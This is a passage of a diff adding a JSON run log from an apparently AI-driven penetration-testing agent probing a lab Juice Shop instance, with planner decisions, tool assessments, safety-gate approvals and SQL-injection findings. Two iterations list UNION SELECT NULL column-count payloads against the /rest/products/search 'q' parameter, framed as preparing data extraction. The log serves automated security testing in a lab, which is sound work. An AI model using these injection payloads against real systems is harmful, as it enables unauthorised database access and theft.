+            "reason_code": "PREMISE_UNMET",
+            "rationale": "No budget, scope or safety stop condition is reported; terminating would waste the confirmed UNION-error signal."
+          },
+          {
+            "action_id": "ACTION-END-003",
+            "applicable": false,
+            "reason_code": "PREMISE_UNMET",
+            "rationale": "Objective OBJ-AUTONOMOUS-001 still has unconfirmed surface; a stop action is premature."
+          }
+        ],
+        "subgoals": [
+          {
+            "subgoal_id": "SG-COLS-1",
+            "statement": "Enumerate the result-column count of the injectable /rest/products/search|q query so a UNION SELECT projection can be shaped for data extraction.",
+            "success_predicate": "One NULL-column count N in 1..10 returns a non-error product response while N-1/N+1 return the SQLITE UNION column-count error."
+          }
+        ],
+        "steps": [
+          {
+            "step": 1,
+            "action_id": "ACTION-PROBE-001",
+            "linked_subgoal_id": "SG-COLS-1"
+          }
+        ],
+        "arguments": {
+          "payload": "zzq')) UNION SELECT NULL--",
+          "variants": [
+            "zzq')) UNION SELECT NULL,NULL--",
+            "zzq')) UNION SELECT NULL,NULL,NULL--",
+            "zzq')) UNION SELECT NULL,NULL,NULL,NULL--",
+            "zzq')) UNION SELECT NULL,NULL,NULL,NULL,NULL--",
+            "zzq')) UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL--",
+            "zzq')) UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL--",
+            "zzq')) UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--",
+            "zzq')) UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--",
+            "zzq')) UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--"
+          ],
+          "method": "GET",
+          "intent_family": "SQLI"
+        }
+      },
+      "safety_decision": "APPROVED",
+      "safety_reason": "SAFETY_GATE_PASSED",
+      "dispatched": false,
+      "intent_evidence_id": null,
+      "result_evidence_id": null,
+      "observation_ids": [
+        "OBS-VERIF-484def69"
+      ],
+      "new_facts_count": 1,
+      "outcome": "FAILURE",
+      "step_id": "STEP-f5c26bf9-004",
+      "agent_id": "autonomous-runner",
+      "attempt": 1,
+      "tool_call_ids": [
+        "CALL-704d78c8490c"
+      ],
+      "evidence_ids": [],
+      "finding_ids": [],
+      "started_at_utc": "2026-12-29T04:22:40.170022Z",
+      "ended_at_utc": "2026-12-29T04:22:40.179047Z",
+      "duration_ms": 9,
+      "decision_origin": "llm_harness",
+      "provider_kind": "HARNESS",
+      "provider_response_id": null,
+      "prompt_sha256": null,
+      "response_sha256": null,
+      "model": "cmc/deepseek/deepseek-v4.1-flash",
+      "provider_latency_ms": 44759.8,
+      "tokens": null,
+      "tool_assessment": [
+        {
+          "action_id": "ACTION-PROBE-001",
+          "applicable": true,
+          "reason_code": "MATCH",
+          "rationale": "Supports one payload plus up to 9 variants under one envelope, so UNION column counts 1..10 can be enumerated with per-variant controls in a single plan instead of ten plans."
+        },
+        {
+          "action_id": "ACTION-WEB-001",
+          "applicable": false,
+          "reason_code": "LOW_YIELD",
+          "rationale": "baseline/quote/balance emits one shape per call with equal noise; SIGNAL already obtained, so batched column-count enumeration is the more discriminating follow-up."
+        },
+        {
+          "action_id": "ACTION-WEB-002",
+          "applicable": false,
+          "reason_code": "FAMILY_MISMATCH",
+          "rationale": "XSS family (inert/escaped tag marker) does not test this q parameter's SQLite UNION error signal."
+        },
+        {
+          "action_id": "ACTION-WEB-003",
+          "applicable": false,
+          "reason_code": "FAMILY_MISMATCH",
+          "rationale": "Path traversal family; no path-shaped signal observed on q, and PATH testing would not resolve the UNION column count."
+        },
+        {
+          "action_id": "ACTION-SCAN-001",
+          "applicable": false,
+          "reason_code": "LOW_YIELD",
+          "rationale": "Inert broad scan cannot issue control-paired SQLI payloads or count UNION columns; adds noise without resolving the confirmed q signal."
+        },
+        {
+          "action_id": "ACTION-RECON-002",
+          "applicable": false,
+          "reason_code": "ALREADY_OBSERVED",
+          "rationale": "Endpoints and parameters are already enumerated in the observation; no new surface classification is needed for this SQLi confirmation step."
+        },
+        {
+          "action_id": "ACTION-RECON-001",
+          "applicable": false,
+          "reason_code": "ALREADY_OBSERVED",
+          "rationale": "Target and service already observed (services=[HTTP, endpoint@/]); rediscovery costs noise without narrowing the q injection point."
+        },
+        {
+          "action_id": "ACTION-END-001",
+          "applicable": false,
+          "reason_code": "PREMISE_UNMET",
+          "rationale": "Stopping now would abandon an active exploitation thread with a verified SIGNAL and no closed subgoal."
+        },
+        {
+          "action_id": "ACTION-END-002",
+          "applicable": false,
+          "reason_code": "PREMISE_UNMET",
+          "rationale": "No budget, scope or safety stop condition is reported; terminating would waste the confirmed UNION-error signal."
+        },
+        {
+          "action_id": "ACTION-END-003",
+          "applicable": false,
+          "reason_code": "PREMISE_UNMET",
+          "rationale": "Objective OBJ-AUTONOMOUS-001 still has unconfirmed surface; a stop action is premature."
+        }
+      ],
+      "plan_version": 4
+    },
+    {
+      "iteration": 5,
+      "decision_id": "DEC-cc56eb41",
+      "timestamp_utc": "2026-12-29T04:23:30.579400Z",
+      "state_fingerprint": "01c87ed18fa7ca1d",
+      "planner_requested_mode": "LLM",
+      "planner_actual_mode": "LLM",
+      "proposal": {
+        "schema_version": "1.0",
+        "plan_id": "PLAN-PROBE-U001",
+        "objective_id": "OBJ-AUTONOMOUS-001",
+        "action_id": "ACTION-PROBE-001",
+        "target_id": "lab-juice-shop",
+        "reason_code": "PRIOR_SIGNAL_UNION_COLUMN_MISMATCH. No hypotheses are registered (hypotheses=[]), so none is cited. Observed state: previous ACTION-PROBE-001 on /rest/products/search:q returned SIGNAL with SQLite \"SELECTs to the left and right of UNION do not have the same number of result columns\", so the q parameter is injectable and the UNION shape was parsed. Expected observation: exactly one of the 10 batched UNION SELECT NULL shapes (1..10 result columns, closure x')) returns product rows instead of the column-count error, revealing the column count. Falsifier: all 10 shapes return the identical column-mismatch error, refuting the '))' closure assumption for q. This is a new payload shape (column enumeration), not a replay of the signalled probe, so the SURFACE_IN_COOLDOWN replay restriction is respected; each shape runs with its own control. Proposal only - the safety gate decides execution.",
+        "confidence": 0.62,
+        "resource_ref": "/rest/products/search|q",
+        "parameter_name": "q",
+        "tool_assessment": [
+          {
+            "action_id": "ACTION-PROBE-001",
+            "applicable": true,
+            "reason_code": "SELECTED",
+            "rationale": "Only tool accepting a payload plus up to 9 variants, so all UNION column-count shapes (1..10 NULLs) are tested in one plan on the injected q parameter."
+          },
+          {
+            "action_id": "ACTION-WEB-001",
+            "applicable": false,
+            "reason_code": "REDUNDANT",
+            "rationale": "baseline/quote/balance families add no discrimination: injection on q is already verified, the open question is column count only."
+          },
+          {
+            "action_id": "ACTION-WEB-002",
+            "applicable": false,
+            "reason_code": "OUT_OF_SCOPE",
+            "rationale": "inert/escaped tag marker families test XSS; current evidence is a SQLite UNION error on q, not reflected markup."
+          },
+          {
+            "action_id": "ACTION-WEB-003",
+            "applicable": false,
+            "reason_code": "OUT_OF_SCOPE",
+            "rationale": "traversal_probe is PATH-family; no observed path signal, and the unresolved SQLI signal takes priority."
+          },
+          {
+            "action_id": "ACTION-SCAN-001",
+            "applicable": false,
+            "reason_code": "LOW_VALUE",
+            "rationale": "yields only CANDIDATE_FINDING; a verified signal on /rest/products/search:q already exists and needs refinement, not more candidates."
+          },
+          {
+            "action_id": "ACTION-RECON-002",
+            "applicable": false,
+            "reason_code": "ALREADY_SATISFIED",
+            "rationale": "endpoints and parameters are already enumerated; preconditions are met but re-enumeration adds no new facts."
+          },
+          {
+            "action_id": "ACTION-RECON-001",
+            "applicable": false,
+            "reason_code": "ALREADY_SATISFIED",
+            "rationale": "target_visible and service_observed (HTTP, endpoint@/) are already established; recon would consume steps for no gain."
+          },
+          {
+            "action_id": "ACTION-END-001",
+            "applicable": false,
+            "reason_code": "PREMATURE",
+            "rationale": "stop action; a verified SQLI signal is unresolved, so terminating now would discard the confirmed finding."
+          },
+          {
+            "action_id": "ACTION-END-002",
+            "applicable": false,
+            "reason_code": "PREMATURE",
+            "rationale": "stop action; SQLI column count unknown, so no reasonable terminal state yet."
+          },
+          {
+            "action_id": "ACTION-END-003",
+            "applicable": false,
+            "reason_code": "PREMATURE",
+            "rationale": "stop action; must first attempt the batched UNION column-count enumeration."
+          }
+        ],
+        "subgoals": [
+          {
+            "subgoal_id": "SG-UNION-COLS",
+            "statement": "Determine the result-column count of the /rest/products/search SQL query so the confirmed SQLite UNION injection on q can be shaped into a data-returning UNION SELECT.",
+            "success_predicate": "One batched shape (x')) UNION SELECT NULL x N--) returns product rows while the others return the column-count error, fixing N."
+          }
+        ],
+        "steps": [
+          {
+            "step": 1,
+            "action_id": "ACTION-PROBE-001",
+            "linked_subgoal_id": "SG-UNION-COLS"
+          }
+        ],
+        "arguments": {
+          "payload": "x')) UNION SELECT NULL--",
+          "variants": [
+            "x')) UNION SELECT NULL,NULL--",
+            "x')) UNION SELECT NULL,NULL,NULL--",
+            "x')) UNION SELECT NULL,NULL,NULL,NULL--",
+            "x')) UNION SELECT NULL,NULL,NULL,NULL,NULL--",
+            "x')) UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL--",
+            "x')) UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL--",
+            "x')) UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--",
+            "x')) UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--"
+          ],
+          "method": "GET",
+          "intent_family": "SQLI"
+        }
+      },
+      "safety_decision": "APPROVED",
+      "safety_reason": "SAFETY_GATE_PASSED",
+      "dispatched": false,
+      "intent_evidence_id": null,
+      "result_evidence_id": null,
+      "observation_ids": [
+        "OBS-VERIF-d1e1f7b6"
+      ],
+      "new_facts_count": 1,
+      "outcome": "FAILURE",
+      "step_id": "STEP-f5c26bf9-005",
+      "agent_id": "autonomous-runner",
+      "attempt": 1,
+      "tool_call_ids": [
+        "CALL-330a264e9880"
+      ],
+      "evidence_ids": [],
+      "finding_ids": [],
+      "started_at_utc": "2026-12-29T04:23:30.565787Z",
+      "ended_at_utc": "2026-12-29T04:23:30.579400Z",
+      "duration_ms": 14,
+      "decision_origin": "llm_harness",
+      "provider_kind": "HARNESS",
+      "provider_response_id": null,
+      "prompt_sha256": null,
+      "response_sha256": null,
+      "model": "cmc/deepseek/deepseek-v4.1-flash",
+      "provider_latency_ms": 50333.4,
+      "tokens": null,
+      "tool_assessment": [
+        {
+          "action_id": "ACTION-PROBE-001",
+          "applicable": true,
+          "reason_code": "SELECTED",
+          "rationale": "Only tool accepting a payload plus up to 9 variants, so all UNION column-count shapes (1..10 NULLs) are tested in one plan on the injected q parameter."
+        },
+        {
+          "action_id": "ACTION-WEB-001",
+          "applicable": false,
+          "reason_code": "REDUNDANT",
+          "rationale": "baseline/quote/balance families add no discrimination: injection on q is already verified, the open question is column count only."
+        },
+        {
+          "action_id": "ACTION-WEB-002",
+          "applicable": false,
+          "reason_code": "OUT_OF_SCOPE",
+          "rationale": "inert/escaped tag marker families test XSS; current evidence is a SQLite UNION error on q, not reflected markup."
+        },
+        {
+          "action_id": "ACTION-WEB-003",
+          "applicable": false,
+          "reason_code": "OUT_OF_SCOPE",
+          "rationale": "traversal_probe is PATH-family; no observed path signal, and the unresolved SQLI signal takes priority."
+        },
+        {
+          "action_id": "ACTION-SCAN-001",
+          "applicable": false,
+          "reason_code": "LOW_VALUE",
+          "rationale": "yields only CANDIDATE_FINDING; a verified signal on /rest/products/search:q already exists and needs refinement, not more candidates."
+        },
+        {
+          "action_id": "ACTION-RECON-002",
+          "applicable": false,
+          "reason_code": "ALREADY_SATISFIED",
+          "rationale": "endpoints and parameters are already enumerated; preconditions are met but re-enumeration adds no new facts."
+        },
+        {
+          "action_id": "ACTION-RECON-001",
+          "applicable": false,
+          "reason_code": "ALREADY_SATISFIED",
+          "rationale": "target_visible and service_observed (HTTP, endpoint@/) are already established; recon would consume steps for no gain."
+        },
+        {
+          "action_id": "ACTION-END-001",
+          "applicable": false,
+          "reason_code": "PREMATURE",
+          "rationale": "stop action; a verified SQLI signal is unresolved, so terminating now would discard the confirmed finding."
+        },
+        {
+          "action_id": "ACTION-END-002",
+          "applicable": false,
+          "reason_code": "PREMATURE",
+          "rationale": "stop action; SQLI column count unknown, so no reasonable terminal state yet."
+        },
+        {
+          "action_id": "ACTION-END-003",
+          "applicable": false,
+          "reason_code": "PREMATURE",
+          "rationale": "stop action; must first attempt the batched UNION column-count enumeration."
+        }
+      ],
+      "plan_version": 5
+    }
+  ],
+  "findings": [
+    {
+      "finding_id": "FIND-PROBE-84c1215d",
+      "family": "SQL_INJECTION",
+      "classification": "IMPACT_PROVEN",
+      "resource_ref": "/rest/products/search",
+      "input_ref": "q",
+      "source_observation_refs": [],
+      "verification_action": "ACTION-PROBE-001",
+      "result_evidence_refs": [
+        "EV-RESULT-8398121243f3",
+        "EV-RESULT-8b52cfd4d55c"
+      ],
+      "confidence": 0.95,
+      "limitations": [
+        "Bounded payload plus benign control; no arbitrary command execution or data dump",
+        "Payload and control are compared by a family sentinel; reflection alone is not proof",
+        "Raw response bodies are not persisted; only a redacted snippet and its hash remain"
+      ],
+      "reason": "Differential impact observed in the payload response and absent from control",
+      "path_input_evidence": null,
+      "step_id": "STEP-f5c26bf9-002",
+      "tool_call_id": "CALL-63c1fcb53e38",
+      "agent_id": "autonomous-runner",
+      "attempt": 1,
+      "timestamp_utc": "2026-12-29T04:20:53.751554Z"
+    },
+    {
+      "finding_id": "FIND-PROBE-346f429f",
+      "family": "IMPACT_PROBE",
+      "classification": "NEGATIVE",
+      "resource_ref": "/rest/products/search",
+      "input_ref": "q",
+      "source_observation_refs": [],
+      "verification_action": "ACTION-PROBE-001",
+      "result_evidence_refs": [
+        "EV-RESULT-f04f770f0cfb",
+        "EV-RESULT-c365a90e0e04"
+      ],
+      "confidence": 0.6,
+      "limitations": [
+        "Bounded payload plus benign control; no arbitrary command execution or data dump",
+        "Payload and control are compared by a family sentinel; reflection alone is not proof",
+        "Raw response bodies are not persisted; only a redacted snippet and its hash remain"
+      ],
+      "reason": "No family signal observed for the payload against its control",
+      "path_input_evidence": null,
+      "step_id": "STEP-f5c26bf9-002",
+      "tool_call_id": "CALL-63c1fcb53e38",
+      "agent_id": "autonomous-runner",
+      "attempt": 1,
+      "timestamp_utc": "2026-12-29T04:20:53.751571Z"
+    },
+    {
+      "finding_id": "FIND-PROBE-4316dfa4",
+      "family": "SQL_INJECTION",
+      "classification": "IMPACT_PROVEN",
+      "resource_ref": "/rest/products/search",
+      "input_ref": "q",
+      "source_observation_refs": [],
+      "verification_action": "ACTION-PROBE-001",
+      "result_evidence_refs": [
+        "EV-RESULT-a6d64eb1910d",
+        "EV-RESULT-645d3c19830a"
+      ],
+      "confidence": 0.95,
+      "limitations": [
+        "Bounded payload plus benign control; no arbitrary command execution or data dump",
+        "Payload and control are compared by a family sentinel; reflection alone is not proof",
+        "Raw response bodies are not persisted; only a redacted snippet and its hash remain"
+      ],
+      "reason": "Differential impact observed in the payload response and absent from control",
+      "path_input_evidence": null,
+      "step_id": "STEP-f5c26bf9-002",
+      "tool_call_id": "CALL-63c1fcb53e38",
+      "agent_id": "autonomous-runner",
+      "attempt": 1,
+      "timestamp_utc": "2026-12-29T04:20:53.751582Z"
+    },
+    {
+      "finding_id": "FIND-PROBE-47121539",
+      "family": "SQL_INJECTION",
+      "classification": "IMPACT_PROVEN",
+      "resource_ref": "/rest/products/search",
+      "input_ref": "q",
+      "source_observation_refs": [],
+      "verification_action": "ACTION-PROBE-001",
+      "result_evidence_refs": [
+        "EV-RESULT-e3783e7f96b3",
+        "EV-RESULT-2a254f4a93ca"
+      ],
+      "confidence": 0.95,
+      "limitations": [
+        "Bounded payload plus benign control; no arbitrary command execution or data dump",
+        "Payload and control are compared by a family sentinel; reflection alone is not proof",
+        "Raw response bodies are not persisted; only a redacted snippet and its hash remain"
+      ],
+      "reason": "Differential impact observed in the payload response and absent from control",
+      "path_input_evidence": null,
+      "step_id": "STEP-f5c26bf9-002",
+      "tool_call_id": "CALL-63c1fcb53e38",
+      "agent_id": "autonomous-runner",
+      "attempt": 1,
+      "timestamp_utc": "2026-12-29T04:20:53.751592Z"
+    },
+    {
+      "finding_id": "FIND-PROBE-e0e39b99",
+      "family": "SQL_INJECTION",
+      "classification": "VERIFIED_IN_LAB",
+      "resource_ref": "/rest/products/search",
+      "input_ref": "q",
+      "source_observation_refs": [],
+      "verification_action": "ACTION-PROBE-001",
+      "result_evidence_refs": [
+        "EV-RESULT-00ef6d4b95bb",
+        "EV-RESULT-cfe824cdccfa"
+      ],
+      "confidence": 0.75,
+      "limitations": [
+        "Bounded payload plus benign control; no arbitrary command execution or data dump",
+        "Payload and control are compared by a family sentinel; reflection alone is not proof",
+        "Raw response bodies are not persisted; only a redacted snippet and its hash remain"
+      ],
+      "reason": "Family signal observed in the payload response and absent from control",
+      "path_input_evidence": null,
+      "step_id": "STEP-f5c26bf9-002",
+      "tool_call_id": "CALL-63c1fcb53e38",
+      "agent_id": "autonomous-runner",
+      "attempt": 1,
+      "timestamp_utc": "2026-12-29T04:20:53.751601Z"
+    },
+    {
+      "finding_id": "FIND-PROBE-908910ff",
+      "family": "SQL_INJECTION",
+      "classification": "IMPACT_PROVEN",
+      "resource_ref": "/rest/products/search",
+      "input_ref": "q",
+      "source_observation_refs": [],
+      "verification_action": "ACTION-PROBE-001",
+      "result_evidence_refs": [
+        "EV-RESULT-89870eefb66c",
+        "EV-RESULT-d22d8ee9b2f0"
+      ],
+      "confidence": 0.95,
+      "limitations": [
+        "Bounded payload plus benign control; no arbitrary command execution or data dump",
+        "Payload and control are compared by a family sentinel; reflection alone is not proof",
+        "Raw response bodies are not persisted; only a redacted snippet and its hash remain"
+      ],
+      "reason": "Differential impact observed in the payload response and absent from control",
+      "path_input_evidence": null,
+      "step_id": "STEP-f5c26bf9-002",
+      "tool_call_id": "CALL-63c1fcb53e38",
+      "agent_id": "autonomous-runner",
+      "attempt": 1,
+      "timestamp_utc": "2026-12-29T04:20:53.751611Z"
+    },
+    {
+      "finding_id": "FIND-PROBE-09f35732",
+      "family": "SQL_INJECTION",
+      "classification": "IMPACT_PROVEN",
+      "resource_ref": "/rest/products/search",
+      "input_ref": "q",
+      "source_observation_refs": [],
+      "verification_action": "ACTION-PROBE-001",
+      "result_evidence_refs": [
+        "EV-RESULT-d71cc9905048",
+        "EV-RESULT-8128d9ba8411"
+      ],
+      "confidence": 0.95,
+      "limitations": [
+        "Bounded payload plus benign control; no arbitrary command execution or data dump",
+        "Payload and control are compared by a family sentinel; reflection alone is not proof",
+        "Raw response bodies are not persisted; only a redacted snippet and its hash remain"
+      ],
+      "reason": "Differential impact observed in the payload response and absent from control",
+      "path_input_evidence": null,
+      "step_id": "STEP-f5c26bf9-002",
+      "tool_call_id": "CALL-63c1fcb53e38",
+      "agent_id": "autonomous-runner",
+      "attempt": 1,
+      "timestamp_utc": "2026-12-29T04:20:53.751620Z"
+    },
+    {
+      "finding_id": "FIND-PROBE-bb984217",
+      "family": "SQL_INJECTION",
+      "classification": "IMPACT_PROVEN",
+      "resource_ref": "/rest/products/search",
+      "input_ref": "q",
+      "source_observation_refs": [],
+      "verification_action": "ACTION-PROBE-001",
+      "result_evidence_refs": [
+        "EV-RESULT-ec71c39dc379",
+        "EV-RESULT-57cb9945f0df"
+      ],
+      "confidence": 0.95,
+      "limitations": [
+        "Bounded payload plus benign control; no arbitrary command execution or data dump",
+        "Payload and control are compared by a family sentinel; reflection alone is not proof",
+        "Raw response bodies are not persisted; only a redacted snippet and its hash remain"
+      ],
+      "reason": "Differential impact observed in the payload response and absent from control",
+      "path_input_evidence": null,
+      "step_id": "STEP-f5c26bf9-002",
+      "tool_call_id": "CALL-63c1fcb53e38",
+      "agent_id": "autonomous-runner",
+      "attempt": 1,
+      "timestamp_utc": "2026-12-29T04:20:53.751629Z"
+    },
+    {
+      "finding_id": "FIND-PROBE-e2f0798a",
+      "family": "SQL_INJECTION",
+      "classification": "IMPACT_PROVEN",
+      "resource_ref": "/rest/products/search",
+      "input_ref": "q",
+      "source_observation_refs": [],
+      "verification_action": "ACTION-PROBE-001",
+      "result_evidence_refs": [
+        "EV-RESULT-58e508ba7cc9",
+        "EV-RESULT-5db14235b0e0"
+      ],
+      "confidence": 0.95,
+      "limitations": [
+        "Bounded payload plus benign control; no arbitrary command execution or data dump",
+        "Payload and control are compared by a family sentinel; reflection alone is not proof",
+        "Raw response bodies are not persisted; only a redacted snippet and its hash remain"
+      ],
+      "reason": "Differential impact observed in the payload response and absent from control",
+      "path_input_evidence": null,
+      "step_id": "STEP-f5c26bf9-002",
+      "tool_call_id": "CALL-63c1fcb53e38",
+      "agent_id": "autonomous-runner",
+      "attempt": 1,
+      "timestamp_utc": "2026-12-29T04:20:53.751638Z"
+    },
+    {
+      "finding_id": "FIND-PROBE-6deefc82",
+      "family": "SQL_INJECTION",
+      "classification": "IMPACT_PROVEN",
+      "resource_ref": "/rest/products/search",
+      "input_ref": "q",
+      "source_observation_refs": [],
+      "verification_action": "ACTION-PROBE-001",
+      "result_evidence_refs": [
+        "EV-RESULT-a6a86b5c915c",
+        "EV-RESULT-13c8aa575a26"
+      ],
+      "confidence": 0.95,
+      "limitations": [
+        "Bounded payload plus benign control; no arbitrary command execution or data dump",
+        "Payload and control are compared by a family sentinel; reflection alone is not proof",
+        "Raw response bodies are not persisted; only a redacted snippet and its hash remain"
+      ],
+      "reason": "Differential impact observed in the payload response and absent from control",
+      "path_input_evidence": null,
+      "step_id": "STEP-f5c26bf9-003",
+      "tool_call_id": "CALL-dff582f9cdb1",
+      "agent_id": "autonomous-runner",
+      "attempt": 1,
+      "timestamp_utc": "2026-12-29T04:21:55.330125Z"
+    }
+  ],
+  "active_verifications_count": 4,
+  "scanner_results": [],
+  "evidence_refs": [
+    "EV-DASHBOARD_RUN_SCOPE-aca0b3a672c8",
+    "EV-INTENT-cde4e2cfc48a",
+    "EV-RESULT-d7df7cf805ef",
+    "EV-INTENT-d167fd7be117",
+    "EV-RESULT-568c597f74d6",
+    "EV-INTENT-8a7b8e290a85",
+    "EV-RESULT-348382815bc7",
+    "EV-INTENT-5537d46a25cc",
+    "EV-RESULT-7f0b14789d70",
+    "EV-INTENT-314d8a4ed45c",
+    "EV-RESULT-48ae7bfa81d2",
+    "EV-INTENT-a259143132a8",
+    "EV-RESULT-9dc983c2a33d",
+    "EV-INTENT-effedcfe5809",
+    "EV-RESULT-e0f9b15b37c0",
+    "EV-INTENT-1c4b99d2c99a",
+    "EV-RESULT-bf5400d09537",
+    "EV-INTENT-3886130b3872",
+    "EV-RESULT-e3a7aeec46a8",
+    "EV-INTENT-6837c3ce457a",
+    "EV-RESULT-0bf21c408779",
+    "EV-INTENT-ab20b1e4a6e6",
+    "EV-RESULT-785a788edd28",
+    "EV-INTENT-9b7660d6ee71",
+    "EV-RESULT-34babffeb7a9",
+    "EV-INTENT-9251cd34650a",
+    "EV-RESULT-ed65551449f3",
+    "EV-INTENT-1ebf319f8ed0",
+    "EV-RESULT-f4397bbcb79a",
+    "EV-INTENT-93a3097bcb7b",
+    "EV-RESULT-74c4a1fb37b7",
+    "EV-INTENT-3c804572842c",
+    "EV-RESULT-d96d48bc9bf9",
+    "EV-INTENT-069d5533a5f9",
+    "EV-RESULT-c54f0151c742",
+    "EV-JUICE_SURFACE_SEED-b794f2ca3d55",
+    "EV-PLAN_VERSION-adfa98437e46",
+    "EV-INTENT-f2b1b933e938",
+    "EV-RESULT-a4d1923a922a",
+    "EV-ACTION_RECON_002_SUMMARY-395dbd0a5ecf",
+    "EV-DECISION-ad3b15a001be",
+    "EV-PLAN_VERSION-712dc4c06abb",
+    "EV-INTENT-77c38162c21d",
+    "EV-RESULT-8398121243f3",
+    "EV-INTENT-743bad6ceb39",
+    "EV-RESULT-8b52cfd4d55c",
+    "EV-ACTION_PROBE_001_VERIFICATION-05e8219f0c88",
+    "EV-INTENT-9c4988221dff",
+    "EV-RESULT-f04f770f0cfb",
+    "EV-INTENT-e4dec142db3a",
+    "EV-RESULT-c365a90e0e04",
+    "EV-ACTION_PROBE_001_VERIFICATION-97310855aa03",
+    "EV-INTENT-9c66f98ba35d",
+    "EV-RESULT-a6d64eb1910d",
+    "EV-INTENT-66135b0fa325",
+    "EV-RESULT-645d3c19830a",
+    "EV-ACTION_PROBE_001_VERIFICATION-6872d15f1943",
+    "EV-INTENT-bd62a0b8e21e",
+    "EV-RESULT-e3783e7f96b3",
+    "EV-INTENT-6c2455af5fd6",
+    "EV-RESULT-2a254f4a93ca",
+    "EV-ACTION_PROBE_001_VERIFICATION-61fb4999275c",
+    "EV-INTENT-66cc5a8da717",
+    "EV-RESULT-00ef6d4b95bb",
+    "EV-INTENT-30c7aec99e16",
+    "EV-RESULT-cfe824cdccfa",
+    "EV-ACTION_PROBE_001_VERIFICATION-6ea1c8375dab",
+    "EV-INTENT-8931a94788cc",
+    "EV-RESULT-89870eefb66c",
+    "EV-INTENT-a257533cde7b",
+    "EV-RESULT-d22d8ee9b2f0",
+    "EV-ACTION_PROBE_001_VERIFICATION-5348de494763",
+    "EV-INTENT-5e4e08ff98de",
+    "EV-RESULT-d71cc9905048",
+    "EV-INTENT-bcede7b29836",
+    "EV-RESULT-8128d9ba8411",
+    "EV-ACTION_PROBE_001_VERIFICATION-f376f9d21122",
+    "EV-INTENT-6a8153537940",
+    "EV-RESULT-ec71c39dc379",
+    "EV-INTENT-eb91a0b47b29",
+    "EV-RESULT-57cb9945f0df",
+    "EV-ACTION_PROBE_001_VERIFICATION-84fceef2f5d2",
+    "EV-INTENT-ba220943cc15",
+    "EV-RESULT-58e508ba7cc9",
+    "EV-INTENT-2259c40d503e",
+    "EV-RESULT-5db14235b0e0",
+    "EV-ACTION_PROBE_001_VERIFICATION-c7fab2b99552",
+    "EV-DECISION-9dc5c40867cf",
+    "EV-REVIEW_CONCLUDED-3bd9a3faa540",
+    "EV-PLAN_VERSION-c47379aecfb8",
+    "EV-INTENT-9f41e7867418",
+    "EV-RESULT-a6a86b5c915c",
+    "EV-INTENT-1dec0c2a5840",
+    "EV-RESULT-13c8aa575a26",
+    "EV-ACTION_PROBE_001_VERIFICATION-77019ae77e71",
+    "EV-DECISION-64dc41f10534",
+    "EV-REVIEW_CONCLUDED-118d6d8387b9",
+    "EV-PLAN_VERSION-0bdf61164749",
+    "EV-DECISION-60cbeb332141",
+    "EV-PLAN_VERSION-44de868b2064",
+    "EV-DECISION-1adcec454b4e"
+  ],
+  "final_state": {
+    "schema_version": "1.0",
+    "run_id": "RUN-DASH-f5c26bf98399419a8b2e0ad38eda5642",
+    "scenario_id": "SCN-001",
+    "objective_id": "OBJ-AUTONOMOUS-001",
+    "phase": "RECON",
+    "remaining_budget": {
+      "actions": 0,
+      "requests": 2,
+      "seconds": 3600.0
+    },
+    "observed_facts": [
+      {
+        "fact_id": "FACT-JUICE-SVC-3f130d7d",
+        "fact_type": "SERVICE",
+        "subject": "lab-juice-shop",
+        "value": "HTTP",
+        "confidence": 1.0,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
+        "fact_id": "FACT-JUICE-EP-958aeddc",
+        "fact_type": "ENDPOINT",
+        "subject": "lab-juice-shop",
+        "value": "/rest/products/search",
+        "confidence": 0.9,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
+        "fact_id": "FACT-JUICE-PARAM-5898bcec",
+        "fact_type": "PARAMETER",
+        "subject": "/rest/products/search",
+        "value": "q",
+        "confidence": 0.8,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
+        "fact_id": "FACT-JUICE-EP-af52537c",
+        "fact_type": "ENDPOINT",
+        "subject": "lab-juice-shop",
+        "value": "/redirect",
+        "confidence": 0.9,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
+        "fact_id": "FACT-JUICE-PARAM-946c598a",
+        "fact_type": "PARAMETER",
+        "subject": "/redirect",
+        "value": "to",
+        "confidence": 0.8,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
+        "fact_id": "FACT-JUICE-EP-25a95d95",
+        "fact_type": "ENDPOINT",
+        "subject": "lab-juice-shop",
+        "value": "/api/Products",
+        "confidence": 0.9,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
+        "fact_id": "FACT-JUICE-EP-2d955e39",
+        "fact_type": "ENDPOINT",
+        "subject": "lab-juice-shop",
+        "value": "/api/Challenges",
+        "confidence": 0.9,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
+        "fact_id": "FACT-JUICE-EP-5892a793",
+        "fact_type": "ENDPOINT",
+        "subject": "lab-juice-shop",
+        "value": "/api/Quantitys",
+        "confidence": 0.9,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
+        "fact_id": "FACT-JUICE-EP-79457397",
+        "fact_type": "ENDPOINT",
+        "subject": "lab-juice-shop",
+        "value": "/api/BasketItems",
+        "confidence": 0.9,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
+        "fact_id": "FACT-JUICE-EP-6e3bb285",
+        "fact_type": "ENDPOINT",
+        "subject": "lab-juice-shop",
+        "value": "/rest/basket/1",
+        "confidence": 0.9,
+        "source_observation_id": "OBS-JUICE-a986f7e3",
+        "source_kind": "EXECUTOR"
+      },
+      {
